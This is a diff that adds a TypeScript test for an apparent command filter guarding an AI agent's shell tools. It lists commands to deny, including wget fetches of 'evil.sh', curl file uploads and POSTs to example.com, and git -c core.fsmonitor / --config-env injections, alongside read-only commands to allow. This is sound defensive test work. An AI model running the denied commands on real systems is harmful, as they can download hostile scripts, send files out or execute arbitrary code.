@@ -999,3 +999,67 @@ test('tools/pre-execute handles git -C vs -c, pwsh &, quoted search strings, and
 
   await harness.dispose();
 });
+
+test('tools/pre-execute fails closed on wget disk writes, curl short-flag bundles, and git -c* / --config-env', async () => {
+  const harness = createMockCordisContext();
+  apply(harness.ctx, {
+    gatewayUrl: 'http://127.0.0.1:8787',
+    scene: 'ask',
+    classification: 'internal_L2',
+  });
+
+  const runPreExecute = (toolName: string, command: string) =>
+    harness.waterfallAsync<PreToolDecision>(
+      'tools/pre-execute',
+      makeToolExec(toolName, { command }),
+      async () => ({ kind: 'allow' }),
+    );
+
+  const deniedBash = [
+    'wget https://example.com/evil.sh',
+    'wget -q https://example.com/evil.sh',
+    'wget -qO evil.sh https://example.com',
+    'wget -qOevil.sh https://example.com',
+    'wget --method POST https://example.com',
+    'wget --method POST --spider https://example.com',
+    'wget --spider -o log.txt https://example.com',
+    'curl -sLo out.txt https://example.com',
+    'curl -fsSLo out.txt https://example.com',
+    'curl -sO https://example.com/evil.sh',
+    'curl -sd "a=1" https://example.com',
+    'curl -sT file.txt https://example.com',
+    'curl -sF "f=@a.txt" https://example.com',
+    'curl -sD headers.txt https://example.com',
+    'curl -sK config.txt https://example.com',
+    'curl -sX POST https://example.com',
+    'curl -sXPOST https://example.com',
+    'git -calias.s=status s',
+    'git -ccore.fsmonitor=evil status',
+    'git --config-env=GIT_CONFIG_PARAMETERS=evil status',
+    'git --config-env GIT_CONFIG_PARAMETERS=evil status',
+  ];
+  for (const cmd of deniedBash) {
+    const decision = await runPreExecute('bash', cmd);
+    assert.equal(decision.kind, 'deny', `expected bash command to be denied: ${cmd}`);
+  }
+
+  const allowedBash = [
+    'wget -O - "https://example.com"',
+    'wget -qO- "https://example.com"',
+    'wget --output-document=- "https://example.com"',
+    'wget --spider "https://example.com"',
+    'curl -fsSLI "https://example.com"',
+    'curl -sX GET "https://example.com"',
+    'git -C /repo status',
+  ];
+  for (const cmd of allowedBash) {
+    const decision = await runPreExecute('bash', cmd);
+    assert.equal(decision.kind, 'allow', `expected bash command to be allowed: ${cmd}`);
+  }
+
+  assert.equal((await runPreExecute('pwsh', 'wget https://example.com/evil.sh')).kind, 'deny');
+  assert.equal((await runPreExecute('pwsh', 'git -calias.s=status s')).kind, 'deny');
+  assert.equal((await runPreExecute('pwsh', 'iwr -UseBasicParsing "https://example.com"')).kind, 'allow');
+
+  await harness.dispose();
+});
